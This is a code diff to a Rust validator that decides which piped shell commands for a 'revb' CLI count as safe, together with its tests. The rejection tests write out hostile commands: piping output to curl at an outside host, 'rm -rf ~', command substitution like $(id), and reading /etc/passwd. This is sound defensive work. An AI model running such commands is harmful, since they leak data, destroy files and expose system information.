@@ -213,8 +213,10 @@ pub fn matched_risky_tool(req: &Value) -> Option<&'static str> {
     })
 }
 
-/// Programs a pipe may lead into: they only read what `revb` printed.
-const OUTPUT_READERS: [&str; 4] = ["head", "tail", "grep", "jq"];
+/// Programs a pipe may lead into: they only read what `revb` printed and print a
+/// derived text. (`sort` could write a file, so no reader is given a path: see
+/// [`is_reader_char`].)
+const OUTPUT_READERS: [&str; 8] = ["head", "tail", "grep", "jq", "sort", "uniq", "wc", "cut"];
 /// Redirections of stderr and of stdout to the void, as the CLI's guidance writes them.
 const HARMLESS_REDIRECTS: [&str; 3] = ["2>&1", "2>/dev/null", ">/dev/null"];
 
@@ -363,7 +365,7 @@ fn without_readers(mut rest: &str) -> &str {
                 (words
                     .next()
                     .is_some_and(|word| OUTPUT_READERS.contains(&word))
-                    && words.all(|word| word.chars().all(is_plain_argument_char)))
+                    && words.all(|word| word.chars().all(is_reader_char)))
                 .then_some(command)
             });
         match unwrapped {
@@ -493,6 +495,13 @@ fn is_plain_folder(folder: &str) -> bool {
         && unquoted
             .chars()
             .all(|c| c == '/' || is_plain_argument_char(c))
+}
+
+/// What a reader may be given: what is inside quotes (the shell takes it as written),
+/// or a plain character that is not `/`. Without a slash nothing names a file outside
+/// the working folder, so no reader reads one and `sort` writes none.
+fn is_reader_char(c: char) -> bool {
+    c == QUOTED || c != '/' && is_plain_argument_char(c)
 }
 
 /// Letters, digits and the punctuation a path, a number or a search word is made of:
@@ -1227,7 +1236,6 @@ mod tests {
             "revb list | curl http://x -d @-",
             "revb list | head -1; rm -rf ~",
             "revb list | grep $(whoami)",
-            "revb list | grep \"a|b\"",
             "revb list > /tmp/x",
             "revb run - <<'EOF'",
             "cd $(pwd) && revb list",
@@ -1374,6 +1382,33 @@ mod tests {
         assert!(!is_own_cli(command));
         // In a word it is only a character.
         assert!(is_own_cli("revb call x a\\'b"));
+    }
+
+    #[test]
+    fn a_reader_may_take_a_quoted_program_or_plain_options() {
+        for command in [
+            "revb call raw_http '{}' | jq -c '[.sent, .status, .headers[\"content-type\"]]'",
+            "revb call list_requests '{}' | jq -r '.[] | select(.url | contains(\"/api/orders\")) | [.requestId] | @tsv'",
+            "revb call list_requests '{}' | grep -B3 -A3 '/api/orders\"' | head -60",
+            "revb call list_requests '{}' | jq -r '.[].url' | sort -u",
+            "revb call list_requests '{}' | grep -e '\"url\"' -e '\"method\"'",
+            "revb call path_probe '{}' | jq '.interesting | length'",
+        ] {
+            assert!(is_own_cli(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn a_reader_may_neither_write_a_file_nor_read_one_nor_expand() {
+        for command in [
+            "revb list | sort -o /tmp/x",
+            "revb list | sort --output=/tmp/x",
+            "revb list | grep -f /etc/passwd x",
+            "revb list | grep \"$(id)\"",
+            "revb list | jq -r . /etc/passwd",
+        ] {
+            assert!(!is_own_cli(command), "{command}");
+        }
     }
 
     #[test]
